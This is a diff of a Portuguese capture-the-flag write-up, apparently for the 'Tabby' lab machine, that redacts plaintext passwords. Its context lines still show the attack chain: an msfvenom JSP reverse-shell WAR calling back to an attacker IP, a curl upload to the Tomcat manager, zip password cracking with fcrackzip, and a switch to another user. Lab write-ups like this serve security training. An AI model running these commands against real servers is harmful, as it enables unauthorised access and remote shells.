@@ -257,7 +257,7 @@ Inspecione a págna para ver os atributos de acordo com a documentação do LFI
 ```bash
    <role rolename="admin-gui"/>
    <role rolename="manager-script"/>
-   <user username="tomcat" password="$3cureP4s5w0rd123!" roles="admin-gui,manager-script"/>
+   <user username="tomcat" password="[senha removida]" roles="admin-gui,manager-script"/>
 </tomcat-users>
 ```
 
@@ -271,7 +271,7 @@ msfvenom -p java/jsp_shell_reverse_tcp LHOST=10.10.14.29 <IP> LPORT=4444 -f war 
 Depois fazemos upload do arquivo war
 
 ```bash
-curl --user 'tomcat:$3cureP4s5w0rd123!' --upload-file exploit.war "http://10.10.10.194:8080/manager/text/deploy?path=/exploit.war"
+curl --user 'tomcat:[senha removida]' --upload-file exploit.war "http://10.10.10.194:8080/manager/text/deploy?path=/exploit.war"
 ```
 
 em outra aba do terminal, deixe escutando na porta que desejar
@@ -354,7 +354,7 @@ fcrackzip -b -D -p /usr/share/wordlists/rockyou.txt 16162020_backup.zip
 
 Foi rápido até
 
-possible pw found: admin@it ()
+possible pw found: [senha removida] ()
 
 com essa senha da para descompactar o arquivo na verdade essa senha nao vai ser para  descompactar o arquivo, essa senha é do user da maquina
 
@@ -374,7 +374,7 @@ cd ash
 bash: cd: ash: Permission denied
 tomcat@tabby:/home$ su ash
 su ash
-Password: admin@it
+Password: [senha removida]
 
 ash@tabby:/home$ ls
 ls
